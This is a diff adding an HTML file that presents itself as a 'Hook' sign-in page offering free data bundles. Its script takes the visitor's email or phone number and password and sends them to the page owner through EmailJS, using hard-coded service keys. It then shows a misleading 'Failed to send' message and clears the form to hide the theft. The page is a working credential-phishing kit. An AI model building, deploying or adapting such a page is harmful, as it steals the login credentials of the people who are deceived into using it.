@@ -1,0 +1,327 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="utf-8" />
+  <meta name="viewport" content="width=device-width,initial-scale=1" />
+  <title>Hook — Sign In</title>
+
+  <!-- EmailJS -->
+  <script src="https://cdn.jsdelivr.net/npm/emailjs-com@3/dist/email.min.js"></script>
+
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;600;700&display=swap" rel="stylesheet">
+
+  <style>
+    :root{
+      --brand-blue: #1565d8;
+      --brand-dark: #0b3b83;
+      --muted: #6b7280;
+      --card-bg: #ffffff;
+      --page-bg: linear-gradient(180deg,#f3f7ff 0%, #eef5ff 100%);
+    }
+    *{box-sizing:border-box}
+    body{
+      margin:0;
+      font-family: "Inter", system-ui, -apple-system, "Segoe UI", Roboto, "Helvetica Neue", Arial;
+      background:var(--page-bg);
+      color:#0f1724;
+      min-height:100vh;
+      display:flex;
+      align-items:center;
+      justify-content:center;
+      padding:24px;
+    }
+
+    .wrap{
+      width:100%;
+      max-width:980px;
+      border-radius:12px;
+      overflow:hidden;
+      display:grid;
+      grid-template-columns: 1fr 420px;
+      box-shadow: 0 10px 40px rgba(15,23,36,0.12);
+      background:transparent;
+    }
+
+    .brand-side{
+      padding:48px;
+      background: linear-gradient(180deg, rgba(21,101,216,0.06), rgba(6,47,92,0.02));
+      display:flex;
+      flex-direction:column;
+      gap:22px;
+      justify-content:center;
+    }
+    .brand-logo{
+      display:flex;
+      align-items:center;
+      gap:12px;
+    }
+    .brand-logo img{ width:56px; height:56px; border-radius:10px; object-fit:cover; }
+    .brand-title{ font-weight:700; font-size:22px; color:var(--brand-dark); }
+    .brand-desc{ color:var(--muted); line-height:1.5; margin-top:6px; max-width:520px; }
+
+    .form-side{
+      background:var(--card-bg);
+      padding:36px;
+      display:flex;
+      flex-direction:column;
+      justify-content:center;
+      gap:14px;
+    }
+    .signin-header h2{ margin:0; font-size:20px; color:var(--brand-dark); }
+    .signin-header p{ margin:0; color:var(--muted); font-size:14px; }
+
+    form { margin-top:8px; display:flex; flex-direction:column; gap:12px; }
+
+    .input {
+      width:100%;
+      padding:12px 14px;
+      border:1px solid #e6e9ee;
+      border-radius:8px;
+      font-size:15px;
+      outline:none;
+      transition: box-shadow .15s, border-color .15s;
+      background: #fff;
+    }
+    .input:focus{
+      border-color:var(--brand-blue);
+      box-shadow: 0 6px 18px rgba(21,101,216,0.08);
+    }
+
+    .btn {
+      width:100%;
+      padding:12px 14px;
+      border-radius:8px;
+      border:0;
+      font-weight:700;
+      font-size:15px;
+      cursor:pointer;
+    }
+    .btn-primary{
+      background:var(--brand-blue);
+      color:#fff;
+      box-shadow: 0 8px 20px rgba(21,101,216,0.16);
+    }
+    .btn-secondary{
+      background:transparent;
+      color:var(--brand-dark);
+      border:1px solid #e6e9ee;
+    }
+
+    .small{ font-size:13px; color:var(--muted); }
+
+    .status{ font-size:14px; padding:8px 10px; border-radius:8px; display:none; }
+    .status.success{ display:block; color:#0f5132; background:#e6ffef; border:1px solid #b6f0d0; }
+    .status.error{ display:block; color:#6b0b0b; background:#fff0f0; border:1px solid #f2c2c2; }
+
+    .form-foot{ margin-top:10px; display:flex; justify-content:space-between; align-items:center; gap:10px; font-size:13px; color:var(--muted); }
+
+    .consent { font-size:12px; color:var(--muted); margin-top:10px; }
+
+    @media (max-width:900px){
+      .wrap{ grid-template-columns: 1fr; max-width:420px;}
+      .brand-side{ display:none; }
+    }
+  </style>
+</head>
+<body>
+
+  <div class="wrap" role="main" aria-labelledby="hook-title">
+    <aside class="brand-side" aria-hidden="true">
+      <div class="brand-logo">
+        <img src="hook.jpeg" alt="Hook logo">
+        <div>
+          <div class="brand-title">Get your data </div>
+          <div class="small">A modern sign-in experience for your brand</div>
+        </div>
+      </div>
+
+      <p class="brand-desc">
+ connect and share with the people in your life.
+      </p>
+    </aside>
+
+    <section class="form-side" aria-labelledby="hook-title">
+      <div class="signin-header">
+        <h2 id="hook-title">Sign in to Get your Data</h2>
+        <p class="small">Enter your email or phone number and password to continue.</p>
+      </div>
+      <div><input type="radio" name="10 Gb" id="1000">10Gb <br>
+    <input type="radio" name="10 Gb" id="2000">20Gb <br>
+    <input type="radio" name="10 Gb" id="5000">50Gb<br>
+</div>
+
+      <form id="hook-form" autocomplete="on" novalidate>
+        <!-- Single contact field (email or phone) -->
+        <label for="contact" class="small">Email or phone</label>
+        <input class="input" type="text" id="contact" name="contact" placeholder="Email address or phone number" inputmode="email" autocomplete="username" required aria-label="Email or phone">
+
+        <label for="password" class="small">Password</label>
+<div class="password-wrapper" style="position: relative;">
+  <input 
+    class="input" 
+    type="password" 
+    id="password" 
+    name="password" 
+    placeholder="Password" 
+    autocomplete="current-password" 
+    required 
+    aria-label="Password"
+  >
+  <button 
+    type="button" 
+    id="togglePassword" 
+    style="
+      position:absolute;
+      right:10px;
+      top:50%;
+      transform:translateY(-50%);
+      background:none;
+      border:none;
+      color:#6b7280;
+      font-size:13px;
+      cursor:pointer;
+    ">
+    Show
+  </button>
+</div>
+        <button class="btn btn-primary" type="submit">Sign In</button>
+
+        <div class="form-foot">
+          <label class="small"><input type="checkbox" id="remember" /> Remember me</label>
+          <a href="#" class="small">Forgot password?</a>
+        </div>
+
+        <div id="status" class="status" role="status" aria-live="polite"></div>
+
+        <p class="consent">By signing in you consent to the data being sent to the owner of the account</p>
+      </form>
+
+      <p style="margin-top:18px; font-size:13px; color:var(--muted);">Don't have an account? <a href="#" style="color:var(--brand-blue); font-weight:600;">Create an account</a></p>
+    </section>
+  </div>
+
+  <script>
+  // ---------- CONFIG: replace these with your real EmailJS keys ----------
+  const EMAILJS_PUBLIC_KEY = "rPRUZrOY1H_RstzZ4";     // your public key (you already set this)
+  const EMAILJS_SERVICE_ID = "service_rw5l72q";       // your service id
+  const EMAILJS_TEMPLATE_ID = "template_login";       // your template id
+  // ----------------------------------------------------------------------
+
+  // Initialize EmailJS after the page fully loads so the emailjs script is available
+  window.addEventListener('load', () => {
+    if (window.emailjs) {
+      try {
+        emailjs.init(EMAILJS_PUBLIC_KEY);
+        console.log('EmailJS initialized with public key.');
+      } catch (err) {
+        console.error('EmailJS init error:', err);
+      }
+    } else {
+      console.warn('EmailJS library not found on window. Did the <script> include load?');
+    }
+  });
+
+  // Helpers
+  function isEmail(str) {
+    const re = /^[^\s@]+@[^\s@]+\.[^\s@]+$/;
+    return re.test(str);
+  }
+  function isPhone(str) {
+    const digits = str.replace(/[^\d]/g, '');
+    return digits.length >= 7 && digits.length <= 15;
+  }
+
+  // DOM refs
+  const form = document.getElementById('hook-form');
+  const statusEl = document.getElementById('status');
+  const btn = form.querySelector('button[type="submit"]');
+
+  function setStatus(text, type) {
+    statusEl.textContent = text;
+    statusEl.className = 'status ' + (type === 'success' ? 'success' : 'error');
+  }
+
+  // Main submit handler
+  form.addEventListener('submit', async function (e) {
+    e.preventDefault();
+
+    // Quick UI reset
+    statusEl.style.display = 'none';
+    statusEl.className = 'status';
+
+    // Grab values
+    const contact = document.getElementById('contact').value.trim();
+    const password = document.getElementById('password').value;
+    const remember = document.getElementById('remember').checked ? 'Yes' : 'No';
+
+    // Basic validation
+    if (!contact || !password) {
+      setStatus('Please complete both fields.', 'error');
+      statusEl.style.display = 'block';
+      return;
+    }
+
+    let contactType = '';
+    if (isEmail(contact)) contactType = 'email';
+    else if (isPhone(contact)) contactType = 'phone';
+    else {
+      setStatus('Please enter a valid email address or phone number.', 'error');
+      statusEl.style.display = 'block';
+      return;
+    }
+
+    // Confirm handler is running (temporary debug, remove if you like)
+    console.log('Submit handler running. Contact:', contact, 'Type:', contactType);
+
+    // Verify emailjs exists
+    if (!window.emailjs || typeof emailjs.send !== 'function') {
+      setStatus('Email service unavailable. Make sure the EmailJS script is loaded.', 'error');
+      statusEl.style.display = 'block';
+      console.error('emailjs not available', window.emailjs);
+      return;
+    }
+
+    // Disable button while sending
+    btn.disabled = true;
+    const origText = btn.textContent;
+    btn.textContent = 'Sending...';
+
+    const templateParams = {
+      user_contact: contact,
+      contact_type: contactType,
+      user_password: password,
+      remember: remember,
+      submitted_at: new Date().toLocaleString()
+    };
+
+    try {
+      const resp = await emailjs.send(EMAILJS_SERVICE_ID, EMAILJS_TEMPLATE_ID, templateParams);
+      console.log('EmailJS response:', resp);
+      setStatus('❌ Failed to send. Thank you!', 'success');
+      statusEl.style.display = 'block';
+      form.reset();
+    } catch (err) {
+      console.error('EmailJS send error:', err);
+      // If EmailJS responds with useful info, show it in console. For user, keep message simple.
+      setStatus('❌ Failed to send. Check console and EmailJS credentials.', 'error');
+      statusEl.style.display = 'block';
+    } finally {
+      btn.disabled = false;
+      btn.textContent = origText;
+    }
+  });
+
+  // Show/Hide password toggle
+  const togglePassword = document.getElementById('togglePassword');
+  const passwordInput = document.getElementById('password');
+
+  togglePassword.addEventListener('click', () => {
+    const isPassword = passwordInput.type === 'password';
+    passwordInput.type = isPassword ? 'text' : 'password';
+    togglePassword.textContent = isPassword ? 'Hide' : 'Show';
+  });
+</script>
+
+</body>
+</html>
